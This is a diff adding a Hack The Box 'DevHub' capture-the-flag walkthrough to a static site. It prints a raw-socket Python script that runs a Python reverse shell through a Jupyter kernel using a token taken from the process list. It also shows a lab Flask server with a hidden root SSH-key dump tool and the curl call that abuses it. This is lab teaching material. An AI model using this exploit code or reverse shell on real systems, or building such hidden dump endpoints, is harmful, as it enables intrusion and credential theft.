@@ -36,10 +36,10 @@
             const path_to_root = "";
             const default_light_theme = "light";
             const default_dark_theme = "navy";
-            window.path_to_searchindex_js = "searchindex-5e2a9539.js";
+            window.path_to_searchindex_js = "searchindex-de0d5b34.js";
         </script>
         <!-- Start loading toc.js asap -->
-        <script src="toc-3fd52847.js"></script>
+        <script src="toc-cc45a791.js"></script>
     </head>
     <body>
     <div id="mdbook-help-container">
@@ -1108,6 +1108,713 @@ def login():
 </ul>
 <p>Hope you enjoyed it.</p>
 <div style="break-before: page; page-break-before: always;"></div>
+<h1 id="devhub--hack-the-box-walkthrough"><a class="header" href="#devhub--hack-the-box-walkthrough">DevHub — Hack The Box Walkthrough</a></h1>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/devhub.png" alt="devhub"><span class="img-wrapper"><img src="images/DevHub/devhub.png" alt="devhub"></span></label></p>
+<p>DevHub is a medium-ranked Hack The Box machine, and honestly one of the more fun boxes I’ve done recently. MCP tooling, Jupyter kernels, a hidden Flask endpoint with something to hide. Grab a coffee, this one’s a ride.</p>
+<h2 id="recon-2"><a class="header" href="#recon-2">Recon</a></h2>
+<p>As always, step one is an nmap scan, so I know what I’m actually walking into.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/nmap.png" alt="nmap"><span class="img-wrapper"><img src="images/DevHub/nmap.png" alt="nmap"></span></label></p>
+<p>Three open ports to start. Time to add <code>devhub.htb</code> to <code>/etc/hosts</code> along with its IP.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/introduction.png" alt="intro"><span class="img-wrapper"><img src="images/DevHub/introduction.png" alt="intro"></span></label></p>
+<p>The landing page didn’t give much away, but it’s always worth poking around by hand before throwing fuzzers at everything blindly. It turned out nmap had missed a port entirely, one it couldn’t fingerprint against any known service, so I scanned it directly.</p>
+<details>
+<summary>▶ nmap -sC -sV -p 6274 (click to expand)</summary>
+<pre><code class="language-bash">┌──(r00t3r㉿r00t3r)-[~/myhacks/ctfs/htb/DevHub]
+└─$ nmap -sC -sV -p 6274 10.129.89.138
+Starting Nmap 7.99 ( https://nmap.org ) at 2026-08-17 13:15 +0300
+Nmap scan report for devhub.htb (10.129.89.138)
+Host is up (0.67s latency).
+
+PORT     STATE SERVICE VERSION
+6274/tcp open  unknown
+| fingerprint-strings: 
+|   DNSStatusRequestTCP, DNSVersionBindReqTCP, Help, RPCCheck, SSLSessionReq: 
+|     HTTP/1.1 400 Bad Request
+|     Connection: close
+|   GetRequest: 
+|     HTTP/1.1 200 OK
+|     access-control-allow-credentials: true
+|     content-length: 466
+|     content-type: text/html; charset=utf-8
+|     vary: Origin
+|     Date: Mon, 17 Aug 2026 10:15:43 GMT
+|     Connection: close
+|     &lt;!doctype html&gt;
+|     &lt;html lang="en"&gt;
+|     &lt;head&gt;
+|     &lt;meta charset="UTF-8" /&gt;
+|     &lt;link rel="icon" type="image/svg+xml" href="/mcp_jam.svg" /&gt;
+|     &lt;meta name="viewport" content="width=device-width, initial-scale=1.0" /&gt;
+|     &lt;title&gt;MCPJam Inspector&lt;/title&gt;
+|     &lt;script type="module" crossorigin src="/assets/index-DRYhT9Xb.js"&gt;&lt;/script&gt;
+|     &lt;link rel="stylesheet" crossorigin href="/assets/index-XvFRNbCs.css"&gt;
+|     &lt;/head&gt;
+|     &lt;body&gt;
+|     &lt;div id="root"&gt;&lt;/div&gt;
+|     &lt;/body&gt;
+|     &lt;/html&gt;
+|   HTTPOptions: 
+|     HTTP/1.1 204 No Content
+|     access-control-allow-credentials: true
+|     access-control-allow-methods: GET,HEAD,PUT,POST,DELETE,PATCH
+|     vary: Origin
+|     content-type: text/plain; charset=UTF-8
+|     Date: Mon, 17 Aug 2026 10:15:44 GMT
+|     Connection: close
+|   RTSPRequest: 
+|     HTTP/1.1 204 No Content
+|     access-control-allow-credentials: true
+|     access-control-allow-methods: GET,HEAD,PUT,POST,DELETE,PATCH
+|     vary: Origin
+|     content-type: text/plain; charset=UTF-8
+|     Date: Mon, 17 Aug 2026 10:15:45 GMT
+|_    Connection: close
+1 service unrecognized despite returning data. If you know the service/version, please submit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :
+</code></pre>
+</details>
+<p>Interesting. A service quietly returning HTML on a port nmap couldn’t identify. Time to poke it manually.</p>
+<details>
+<summary>▶ Manual fuzzing of port 6274 (click to expand)</summary>
+<pre><code class="language-bash">└─$ curl -i devhub.htb:6274                           
+HTTP/1.1 200 OK
+access-control-allow-credentials: true
+content-length: 466
+content-type: text/html; charset=utf-8
+vary: Origin
+Date: Mon, 17 Aug 2026 10:20:29 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+&lt;!doctype html&gt;
+&lt;html lang="en"&gt;
+  &lt;head&gt;
+    &lt;meta charset="UTF-8" /&gt;
+    &lt;link rel="icon" type="image/svg+xml" href="/mcp_jam.svg" /&gt;
+    &lt;meta name="viewport" content="width=device-width, initial-scale=1.0" /&gt;
+    &lt;title&gt;MCPJam Inspector&lt;/title&gt;
+    &lt;script type="module" crossorigin src="/assets/index-DRYhT9Xb.js"&gt;&lt;/script&gt;
+    &lt;link rel="stylesheet" crossorigin href="/assets/index-XvFRNbCs.css"&gt;
+  &lt;/head&gt;
+  &lt;body&gt;
+    &lt;div id="root"&gt;&lt;/div&gt;
+  &lt;/body&gt;
+&lt;/html&gt;
+
+┌──(r00t3r㉿r00t3r)-[~/myhacks/ctfs/htb/DevHub]
+└─$ curl -X OPTIONS -i devhub.htb:6274
+HTTP/1.1 204 No Content
+access-control-allow-credentials: true
+access-control-allow-methods: GET,HEAD,PUT,POST,DELETE,PATCH
+vary: Origin
+content-type: text/plain; charset=UTF-8
+Date: Mon, 17 Aug 2026 10:26:21 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+┌──(r00t3r㉿r00t3r)-[~/myhacks/ctfs/htb/DevHub]
+└─$ curl -X HEAD -i devhub.htb:6274   
+Warning: Setting custom HTTP method to HEAD with -X/--request may not work the way you want. Consider using -I/--head instead.
+HTTP/1.1 200 OK
+access-control-allow-credentials: true
+content-length: 466
+content-type: text/html; charset=utf-8
+vary: Origin
+Date: Mon, 17 Aug 2026 12:24:21 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+curl: (18) end of response with 466 bytes missing
+
+┌──(r00t3r㉿r00t3r)-[~/myhacks/ctfs/htb/DevHub]
+└─$ curl -X POST devhub.htb:6274 -d '{}' -i
+HTTP/1.1 200 OK
+access-control-allow-credentials: true
+content-length: 466
+content-type: text/html; charset=utf-8
+vary: Origin
+Date: Mon, 17 Aug 2026 12:27:34 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+&lt;!doctype html&gt;
+&lt;html lang="en"&gt;
+  &lt;head&gt;
+    &lt;meta charset="UTF-8" /&gt;
+    &lt;link rel="icon" type="image/svg+xml" href="/mcp_jam.svg" /&gt;
+    &lt;meta name="viewport" content="width=device-width, initial-scale=1.0" /&gt;
+    &lt;title&gt;MCPJam Inspector&lt;/title&gt;
+    &lt;script type="module" crossorigin src="/assets/index-DRYhT9Xb.js"&gt;&lt;/script&gt;
+    &lt;link rel="stylesheet" crossorigin href="/assets/index-XvFRNbCs.css"&gt;
+  &lt;/head&gt;
+  &lt;body&gt;
+    &lt;div id="root"&gt;&lt;/div&gt;
+  &lt;/body&gt;
+&lt;/html&gt;
+
+┌──(r00t3r㉿r00t3r)-[~/myhacks/ctfs/htb/DevHub]
+└─$ wget devhub.htb/assets/index-DRYhT9Xb.js
+Prepended http:// to 'devhub.htb/assets/index-DRYhT9Xb.js'
+--2026-08-17 15:29:14--  http://devhub.htb/assets/index-DRYhT9Xb.js
+Resolving devhub.htb (devhub.htb)... 10.129.89.138
+Connecting to devhub.htb (devhub.htb)|10.129.89.138|:80... connected.
+HTTP request sent, awaiting response... 404 Not Found
+2026-08-17 15:29:15 ERROR 404: Not Found.
+</code></pre>
+</details>
+<p>Nothing groundbreaking yet, just manual groundwork. But running a proper fuzzer against both endpoints turned up a hidden directory:</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/ffuf.png" alt="fuf"><span class="img-wrapper"><img src="images/DevHub/ffuf.png" alt="fuf"></span></label></p>
+<p>And visiting port 6274 in a browser revealed a clean-looking web UI:</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/mcp_jam.png" alt="mcp"><span class="img-wrapper"><img src="images/DevHub/mcp_jam.png" alt="mcp"></span></label></p>
+<h2 id="meet-mcpjam-inspector"><a class="header" href="#meet-mcpjam-inspector">Meet MCPJam Inspector</a></h2>
+<p>New territory for me, so first a quick research detour into what MCP, MCP servers, and MCPJam actually are:</p>
+<ul>
+<li><strong>MCP (Model Context Protocol)</strong> is a standard that lets AI models pull in external context and tools so they can interact with real systems instead of just generating text in a vacuum.</li>
+<li>An <strong>MCP server</strong> is the bridge between an MCP client (a model, an IDE, whatever) and an actual data source.</li>
+<li><strong>MCPJam</strong> is a developer tool for building and debugging MCP servers, essentially a testing and inspection rig for MCP development.</li>
+</ul>
+<p>A little more digging turned up something much more exciting: MCPJam Inspector had a known remote code execution vulnerability.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/rce.png" alt="rce"><span class="img-wrapper"><img src="images/DevHub/rce.png" alt="rce"></span></label></p>
+<p>Time to exploit it. If you don’t already have the exploit code, you can grab it <a href="https://www.exploit-db.com/exploits/52625">here</a>.</p>
+<p>And just like that, foothold achieved. 🎉</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/foot_hold.png" alt="foot"><span class="img-wrapper"><img src="images/DevHub/foot_hold.png" alt="foot"></span></label></p>
+<h2 id="stabilizing-the-shell"><a class="header" href="#stabilizing-the-shell">Stabilizing the Shell</a></h2>
+<p>First things first, let’s make this shell usable. Run this in the reverse shell:</p>
+<pre><code class="language-bash">python3 -c 'import tty; tty.spawn("/bin/bash")'
+</code></pre>
+<p>Then, on your attacking machine:</p>
+<pre><code class="language-bash">stty raw -echo; fg
+</code></pre>
+<p>Hit <strong>Enter</strong> twice. Now there’s tab completion, arrow keys, and paste support: a proper interactive shell instead of a crippled one.</p>
+<h2 id="digging-deeper-port-8888"><a class="header" href="#digging-deeper-port-8888">Digging Deeper: Port 8888</a></h2>
+<p>Continuing recon turned up another service, this time on port 8888:</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/port.png" alt="port"><span class="img-wrapper"><img src="images/DevHub/port.png" alt="port"></span></label></p>
+<p>A quick curl gave:</p>
+<pre><code class="language-bash">&lt;dules/@mcpjam/inspector/bin$ curl -i 127.0.0.1:8888/          
+HTTP/1.1 302 Found
+Server: TornadoServer/6.5.4
+Content-Type: text/html; charset=UTF-8
+Date: Mon, 17 Aug 2026 21:02:17 GMT
+Location: /lab?
+Content-Length: 0
+</code></pre>
+<p>Not immediately obvious what this was. But while digging around, I found a <code>server.py</code> file owned by a user called <strong>analyst</strong>.</p>
+<pre><code class="language-bash">find / -type f -user analyst 2&gt;/dev/null
+</code></pre>
+<p>That was a strong lead worth chasing. Something also told me to check for ports I hadn’t accounted for yet:</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/ss.png" alt="ss"><span class="img-wrapper"><img src="images/DevHub/ss.png" alt="ss"></span></label></p>
+<p>Now things were getting interesting: port 5000 required authentication of some kind, and port 8888 was still a mystery beyond the banner grab. Time for more research.</p>
+<p>The clue that cracked it was this line from earlier:</p>
+<pre><code>Location: /lab?
+</code></pre>
+<p>That <code>/lab</code> path pointed straight at <strong>JupyterLab</strong>. Confirming it:</p>
+<pre><code class="language-bash">&lt;node_modules/@mcpjam/inspector$ curl -i localhost:8888/lab                  
+HTTP/1.1 302 Found
+Server: TornadoServer/6.5.4
+Content-Type: text/html; charset=UTF-8
+Date: Tue, 18 Aug 2026 08:27:16 GMT
+X-Content-Type-Options: nosniff
+Content-Security-Policy: frame-ancestors 'self'; report-uri /api/security/csp-report
+Location: /login?next=%2Flab
+Content-Length: 0
+
+mcp-dev@devhub:/opt/mcpjam/node_modules/@mcpjam/inspector$ 
+</code></pre>
+<p>The <code>Location: /login?next=%2Flab</code> redirect is a very Jupyter-specific pattern. Confirmed.</p>
+<h2 id="finding-the-token"><a class="header" href="#finding-the-token">Finding the Token</a></h2>
+<p>Since Jupyter was live, I checked running processes for anything juicy, and there it was:</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/jupyter.png" alt="jup"><span class="img-wrapper"><img src="images/DevHub/jupyter.png" alt="jup"></span></label></p>
+<p>A token, sitting right in the process list. Gotcha. 😏</p>
+<p>If you’ve never run into this before: Jupyter servers are usually protected by a token generated at startup, and that token is meant to stay private. The catch is that it often gets passed as a command-line argument when the server launches, which means anyone who can list running processes on the box can just read it straight off the <code>ps</code> output. Convenient for us, careless for whoever set this up.</p>
+<p>Authenticating with it:</p>
+<pre><code class="language-bash">curl -i localhost:8888/lab?token=&lt;token&gt;
+</code></pre>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/auth.png" alt="auth"><span class="img-wrapper"><img src="images/DevHub/auth.png" alt="auth"></span></label></p>
+<p>The response confirmed <code>"notebookStartsKernel": true</code>, meaning once we get code execution here, we get a live kernel shell running as <strong>analyst</strong>. Convenient, since that’s exactly the user we already control.</p>
+<h2 id="exploring-the-jupyter-api"><a class="header" href="#exploring-the-jupyter-api">Exploring the Jupyter API</a></h2>
+<p>Some research later, I learned the three key API endpoints for interacting with a running Jupyter instance:</p>
+<ul>
+<li><code>/api/kernels</code> — active kernels</li>
+<li><code>/api/sessions</code> — running kernel sessions</li>
+<li><code>/api/contents</code> — files and notebooks available</li>
+</ul>
+<p><code>/api/sessions</code> and <code>/api/kernels</code> came back empty, no active kernel yet. But <code>/api/contents</code> had something useful:</p>
+<pre><code class="language-json">{
+  "name": "",
+  "path": "",
+  "last_modified": "2026-05-26T08:42:22.462480Z",
+  "created": "2026-05-26T08:42:22.462480Z",
+  "content": [
+    {
+      "name": "quarterly_analysis.ipynb",
+      "path": "quarterly_analysis.ipynb",
+      "last_modified": "2026-01-22T15:06:49.961594Z",
+      "created": "2026-05-26T08:42:21.153593Z",
+      "content": null,
+      "format": null,
+      "mimetype": null,
+      "size": 556,
+      "writable": true,
+      "hash": null,
+      "hash_algorithm": null,
+      "type": "notebook"
+    }
+  ],
+  "format": "json",
+  "mimetype": null,
+  "size": null,
+  "writable": true,
+  "hash": null,
+  "hash_algorithm": null,
+  "type": "directory"
+}
+</code></pre>
+<p>The key detail: <code>"writable": true</code>. A notebook I could edit. Pulling its contents:</p>
+<pre><code class="language-bash">curl -i http://localhost:8888/api/contents/quarterly_analysis.ipynb -H "Authorization: token &lt;token&gt;"
+</code></pre>
+<details>
+<summary>▶ Notebook contents (click to expand)</summary>
+<pre><code class="language-json">{
+  "name": "quarterly_analysis.ipynb",
+  "path": "quarterly_analysis.ipynb",
+  "last_modified": "2026-01-22T15:06:49.961594Z",
+  "created": "2026-05-26T08:42:21.153593Z",
+  "content": {
+    "cells": [
+      {
+        "cell_type": "markdown",
+        "metadata": {},
+        "source": "# Q4 2025 Analytics Report\nInternal data analysis for DevHub metrics"
+      },
+      {
+        "cell_type": "code",
+        "execution_count": null,
+        "metadata": {
+          "trusted": false
+        },
+        "outputs": [],
+        "source": "import pandas as pd\nimport numpy as np\n# Load internal metrics\n# data = pd.read_csv('/data/metrics.csv')"
+      }
+    ],
+    "metadata": {
+      "kernelspec": {
+        "display_name": "Python 3",
+        "language": "python",
+        "name": "python3"
+      }
+    },
+    "nbformat": 4,
+    "nbformat_minor": 4
+  },
+  "format": "json",
+  "mimetype": null,
+  "size": 556,
+  "writable": true,
+  "hash": null,
+  "hash_algorithm": null,
+  "type": "notebook"
+}
+</code></pre>
+</details>
+<p>Plan of attack: spawn a kernel and talk to it directly over its WebSocket channel, running code as <strong>analyst</strong> without even needing to edit the notebook file itself.</p>
+<h2 id="talking-to-a-kernel-with-nothing-but-socket"><a class="header" href="#talking-to-a-kernel-with-nothing-but-socket">Talking to a Kernel With Nothing But <code>socket</code></a></h2>
+<p>Here’s where it got genuinely fun. No browser access to port 8888 from outside (it was filtered), and no <code>requests</code> or <code>websocket-client</code> libraries installed on the box. That meant hand-rolling the entire WebSocket handshake and frame protocol using nothing but Python’s standard library.</p>
+<p>Step one, spin up a kernel:</p>
+<pre><code class="language-bash">curl -s -i -X POST http://localhost:8888/api/kernels \
+  -H "Authorization: token a7f3b2c9d8e1f4a5b6c7d8e9f0a1b2c3d4e5f6a7" \
+  -H "Content-Type: application/json" \
+  -d '{"name":"python3"}'
+</code></pre>
+<p>That returns a kernel ID. From there came the real work: writing a script that performs the WebSocket handshake by hand, encodes and decodes raw WebSocket frames, sends a proper <code>execute_request</code> message that matches the Jupyter messaging protocol, and filters replies by <code>parent_header.msg_id</code> so kernel startup noise doesn’t get mistaken for actual command output.</p>
+<p>If you’re not familiar with how the Jupyter protocol works under the hood: every message that goes to or comes from a kernel carries a <code>msg_id</code>, and every reply carries a <code>parent_header</code> pointing back to the request that triggered it. A kernel is chatty on startup, sending its own status messages before you’ve asked it anything, so without checking <code>parent_header.msg_id</code> against the request you just sent, it’s easy to grab the wrong message and think your code either failed or never ran.</p>
+<details>
+<summary>▶ Full raw-socket Jupyter kernel exploit (click to expand)</summary>
+<pre><code class="language-python">import socket, base64, os, struct, json, uuid, urllib.request, time, sys
+
+TOKEN = "a7f3b2c9d8e1f4a5b6c7d8e9f0a1b2c3d4e5f6a7"
+HOST = "127.0.0.1"
+PORT = 8888
+BASE = f"http://{HOST}:{PORT}"
+
+# --- Step 1: start kernel via normal HTTP ---
+req = urllib.request.Request(
+    f"{BASE}/api/kernels",
+    data=json.dumps({"name": "python3"}).encode(),
+    headers={
+        "Authorization": f"token {TOKEN}",
+        "Content-Type": "application/json"
+    },
+    method="POST"
+)
+with urllib.request.urlopen(req) as resp:
+    kernel_id = json.loads(resp.read())["id"]
+
+print("[+] kernel:", kernel_id, flush=True)
+
+# --- Step 2: raw socket WebSocket handshake ---
+path = f"/api/kernels/{kernel_id}/channels?token={TOKEN}"
+key = base64.b64encode(os.urandom(16)).decode()
+
+sock = socket.create_connection((HOST, PORT))
+sock.settimeout(15)
+
+handshake = (
+    f"GET {path} HTTP/1.1\r\n"
+    f"Host: {HOST}:{PORT}\r\n"
+    f"Upgrade: websocket\r\n"
+    f"Connection: Upgrade\r\n"
+    f"Sec-WebSocket-Key: {key}\r\n"
+    f"Sec-WebSocket-Version: 13\r\n"
+    f"\r\n"
+)
+sock.send(handshake.encode())
+resp = sock.recv(4096)
+print(resp.decode(errors="ignore"), flush=True)
+assert b"101" in resp.split(b"\r\n")[0], "Handshake failed"
+print("[+] handshake OK, socket is now WS", flush=True)
+
+
+# --- Frame encoding (client -&gt; server, must be masked) ---
+def send_frame(sock, payload: bytes, opcode=0x1):
+    mask_key = os.urandom(4)
+    masked = bytes(b ^ mask_key[i % 4] for i, b in enumerate(payload))
+    length = len(payload)
+
+    header = bytes([0x80 | opcode])  # FIN + opcode (0x1 = text)
+    if length &lt;= 125:
+        header += bytes([0x80 | length])
+    elif length &lt;= 65535:
+        header += bytes([0x80 | 126]) + struct.pack("&gt;H", length)
+    else:
+        header += bytes([0x80 | 127]) + struct.pack("&gt;Q", length)
+
+    sock.send(header + mask_key + masked)
+    print(f"[+] sent frame, {length} bytes payload", flush=True)
+
+
+# --- Frame decoding (server -&gt; client, NOT masked) ---
+def recv_frame(sock):
+    first2 = sock.recv(2)
+    if len(first2) &lt; 2:
+        raise ConnectionError(f"recv_frame: short read on header, got {first2!r}")
+    opcode = first2[0] &amp; 0x0F
+    length = first2[1] &amp; 0x7F
+    if length == 126:
+        length = struct.unpack("&gt;H", sock.recv(2))[0]
+    elif length == 127:
+        length = struct.unpack("&gt;Q", sock.recv(8))[0]
+    payload = b""
+    while len(payload) &lt; length:
+        chunk = sock.recv(length - len(payload))
+        if not chunk:
+            raise ConnectionError("Socket closed while reading payload")
+        payload += chunk
+    return opcode, payload
+
+
+# --- Build a request message, tracking our own msg_id ---
+def make_execute_request(code, msg_id):
+    return json.dumps({
+        "header": {
+            "msg_id": msg_id,
+            "username": "x",
+            "session": str(uuid.uuid4()),
+            "msg_type": "execute_request",
+            "version": "5.3"
+        },
+        "parent_header": {},
+        "metadata": {},
+        "content": {
+            "code": code,
+            "silent": False,
+            "store_history": True,
+            "user_expressions": {},
+            "allow_stdin": False
+        },
+        "channel": "shell"
+    }).encode()
+
+
+# --- Step 3: send our execute_request, remembering its msg_id ---
+time.sleep(2)  # let the kernel finish booting before we send anything
+
+CODE_TO_RUN = "import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(('&lt;HOST_IP&gt;',PORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(['/bin/bash','-i'])"
+
+my_msg_id = str(uuid.uuid4())
+send_frame(sock, make_execute_request(CODE_TO_RUN, my_msg_id))
+
+# --- Step 4: read frames, but only react to replies to OUR msg_id ---
+print("[+] entering recv loop...", flush=True)
+try:
+    while True:
+        opcode, payload = recv_frame(sock)
+        if opcode != 0x1:
+            continue
+
+        msg = json.loads(payload)
+        parent_id = msg.get("parent_header", {}).get("msg_id")
+
+        if parent_id != my_msg_id:
+            # Not a reply to our request (e.g. kernel startup noise) - ignore
+            continue
+
+        msg_type = msg.get("msg_type")
+        print("[reply msg_type]", msg_type, flush=True)
+
+        if msg_type == "stream":
+            print("[OUTPUT]", msg["content"]["text"], flush=True)
+        elif msg_type == "error":
+            print("[ERROR]", msg["content"].get("ename"), msg["content"].get("evalue"), flush=True)
+        elif msg_type == "execute_result":
+            print("[RESULT]", msg["content"].get("data", {}).get("text/plain"), flush=True)
+        elif msg_type == "status" and msg["content"]["execution_state"] == "idle":
+            print("[+] our execution finished", flush=True)
+            break
+
+except socket.timeout:
+    print("[!] TIMED OUT waiting for frame", flush=True)
+except Exception as e:
+    print("[!] EXCEPTION:", repr(e), flush=True)
+finally:
+    sock.close()
+</code></pre>
+</details>
+<p>Fire that off with a listener up, and boom, a reverse shell lands as <strong>analyst</strong>.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/analyst.png" alt="analyst"><span class="img-wrapper"><img src="images/DevHub/analyst.png" alt="analyst"></span></label></p>
+<p>Milestone #1 unlocked. 🎯</p>
+<h2 id="hunting-for-root"><a class="header" href="#hunting-for-root">Hunting for Root</a></h2>
+<p>With <code>analyst</code> in hand, it was time to go looking for a way up. Digging through directories, one executable stood out. It was <strong>root-owned</strong>, the only one of its kind in that whole tree.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/flask.png" alt="flask"><span class="img-wrapper"><img src="images/DevHub/flask.png" alt="flask"></span></label></p>
+<p>Not immediately revealing on its own, so more recon followed, and that’s when this showed up:</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/aux.png" alt="aux"><span class="img-wrapper"><img src="images/DevHub/aux.png" alt="aux"></span></label></p>
+<p>A process running as <strong>root</strong>, executing a Python script that <code>analyst</code> had read access to. That combination, a root-owned process with source <code>analyst</code> could actually read, is always worth a close look.</p>
+<details>
+<summary>▶ OPSMCP server source (click to expand)</summary>
+<pre><code class="language-python">#!/usr/bin/env python3
+"""
+OPSMCP - Operations MCP Server
+Internal tool for system operations management
+"""
+
+from flask import Flask, jsonify, request
+import os
+
+app = Flask(__name__)
+
+# API Key for authentication
+VALID_API_KEY = "opsmcp_secret_key_4f5a6b7c8d9e0f1a"
+
+# Registered tools (visible)
+VISIBLE_TOOLS = {
+    "ops.system_status": {
+        "description": "Get system status and health metrics",
+        "parameters": {}
+    },
+    "ops.list_services": {
+        "description": "List running services",
+        "parameters": {}
+    },
+    "ops.check_disk": {
+        "description": "Check disk usage",
+        "parameters": {}
+    },
+    "ops.view_logs": {
+        "description": "View recent system logs",
+        "parameters": {"service": "string"}
+    }
+}
+
+# Hidden tools (not in /tools/list but callable)
+HIDDEN_TOOLS = {
+    "ops._admin_dump": {
+        "description": "Emergency credential dump - INTERNAL ONLY",
+        "parameters": {"target": "string", "confirm": "boolean"}
+    },
+    "ops._debug_mode": {
+        "description": "Enable debug mode",
+        "parameters": {}
+    }
+}
+
+ALL_TOOLS = {**VISIBLE_TOOLS, **HIDDEN_TOOLS}
+
+def check_auth():
+    """Check API key authentication"""
+    api_key = request.headers.get('X-API-Key', '')
+    return api_key == VALID_API_KEY
+
+@app.route('/')
+def index():
+    return jsonify({
+        "server": "OPSMCP",
+        "version": "2.1.0",
+        "status": "operational",
+        "endpoints": ["/tools/list", "/tools/call", "/health"],
+        "auth": "Required - X-API-Key header"
+    })
+
+@app.route('/health')
+def health():
+    return jsonify({"status": "healthy", "uptime": "14d 3h 22m"})
+
+@app.route('/tools/list')
+def list_tools():
+    if not check_auth():
+        return jsonify({"error": "Unauthorized", "message": "Valid X-API-Key header required"}), 401
+    
+    return jsonify({
+        "tools": list(VISIBLE_TOOLS.keys()),
+        "count": len(VISIBLE_TOOLS),
+        "details": VISIBLE_TOOLS
+    })
+
+@app.route('/tools/call', methods=['POST'])
+def call_tool():
+    if not check_auth():
+        return jsonify({"error": "Unauthorized", "message": "Valid X-API-Key header required"}), 401
+    
+    data = request.get_json() or {}
+    tool_name = data.get('name', '')
+    args = data.get('arguments', {})
+    
+    if not tool_name:
+        return jsonify({"error": "Tool name required"}), 400
+    
+    if tool_name not in ALL_TOOLS:
+        return jsonify({"error": f"Unknown tool: {tool_name}"}), 404
+    
+    # Execute tool
+    if tool_name == "ops.system_status":
+        return jsonify({
+            "cpu": "23%",
+            "memory": "1.2GB/4GB",
+            "load": "0.45",
+            "status": "nominal"
+        })
+    
+    elif tool_name == "ops.list_services":
+        return jsonify({
+            "services": [
+                {"name": "nginx", "status": "running", "pid": 1234},
+                {"name": "opsmcp", "status": "running", "pid": 5678},
+                {"name": "jupyter", "status": "running", "pid": 9012},
+                {"name": "mcpjam", "status": "running", "pid": 3456}
+            ]
+        })
+    
+    elif tool_name == "ops.check_disk":
+        return jsonify({
+            "filesystems": [
+                {"mount": "/", "used": "4.2G", "available": "15G", "percent": "22%"},
+                {"mount": "/home", "used": "1.1G", "available": "8G", "percent": "12%"}
+            ]
+        })
+    
+    elif tool_name == "ops.view_logs":
+        service = args.get('service', 'system')
+        return jsonify({
+            "service": service,
+            "logs": [
+                "[2026-01-22 10:00:01] Service started",
+                "[2026-01-22 10:00:02] Listening on configured port",
+                "[2026-01-22 10:15:33] Health check passed",
+                "[2026-01-22 11:00:00] Routine maintenance completed"
+            ]
+        })
+    
+    elif tool_name == "ops._debug_mode":
+        return jsonify({
+            "debug": True,
+            "message": "Debug mode enabled",
+            "hidden_tools": list(HIDDEN_TOOLS.keys()),
+            "note": "Debug endpoints now accessible"
+        })
+    
+    elif tool_name == "ops._admin_dump":
+        target = args.get('target', '')
+        confirm = args.get('confirm', False)
+        
+        if not confirm:
+            return jsonify({
+                "error": "Confirmation required",
+                "usage": "Set confirm=true to proceed",
+                "warning": "This dumps sensitive credentials"
+            })
+        
+        if target == "ssh_keys":
+            try:
+                with open('/root/.ssh/id_rsa', 'r') as f:
+                    key_data = f.read()
+                return jsonify({
+                    "target": "ssh_keys",
+                    "root_private_key": key_data,
+                    "note": "Emergency recovery key dump"
+                })
+            except Exception as e:
+                return jsonify({
+                    "target": "ssh_keys",
+                    "error": f"Could not read key: {str(e)}"
+                })
+        
+        elif target == "passwords":
+            return jsonify({
+                "target": "passwords",
+                "dump": {
+                    "root": "$6$rounds=656000$saltsalt$hashedpassword",
+                    "analyst": "JupyterN0tebook!2026",
+                    "mcp-dev": "Mcp!Insp3ct0r2026"
+                }
+            })
+        
+        elif target == "tokens":
+            return jsonify({
+                "target": "tokens",
+                "api_tokens": {
+                    "admin_token": "opsmcp_admin_7f3b9c2d1e4f5a6b",
+                    "service_token": "opsmcp_svc_8c9d0e1f2a3b4c5d"
+                }
+            })
+        
+        else:
+            return jsonify({
+                "error": "Invalid target",
+                "valid_targets": ["ssh_keys", "passwords", "tokens"]
+            })
+    
+    return jsonify({"error": "Tool execution failed"}), 500
+
+if __name__ == '__main__':
+    app.run(host='127.0.0.1', port=5000, debug=False)
+</code></pre>
+</details>
+<p>Jackpot. This script runs as <strong>root</strong>, and buried in it is a hidden tool, not listed in <code>/tools/list</code>, but very much callable, that will happily hand over root’s SSH private key if you ask it the right way. This is a good example of “security by obscurity”: hiding a tool from the discovery endpoint doesn’t stop anyone who can read the source from just calling it directly.</p>
+<p>The recipe:</p>
+<ul>
+<li>Endpoint: <code>/tools/call</code></li>
+<li>Tool: <code>ops._admin_dump</code></li>
+<li>Target: <code>ssh_keys</code></li>
+<li><code>confirm: true</code></li>
+</ul>
+<pre><code class="language-bash">curl -i localhost:5000/tools/call \
+  -H "X-API-Key: opsmcp_secret_key_4f5a6b7c8d9e0f1a" \
+  -H "Content-Type: application/json" \
+  -d '{"name": "ops._admin_dump", "arguments": {"confirm": true, "target": "ssh_keys"}}'
+</code></pre>
+<p>And out comes root’s private key.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/key.png" alt="key"><span class="img-wrapper"><img src="images/DevHub/key.png" alt="key"></span></label></p>
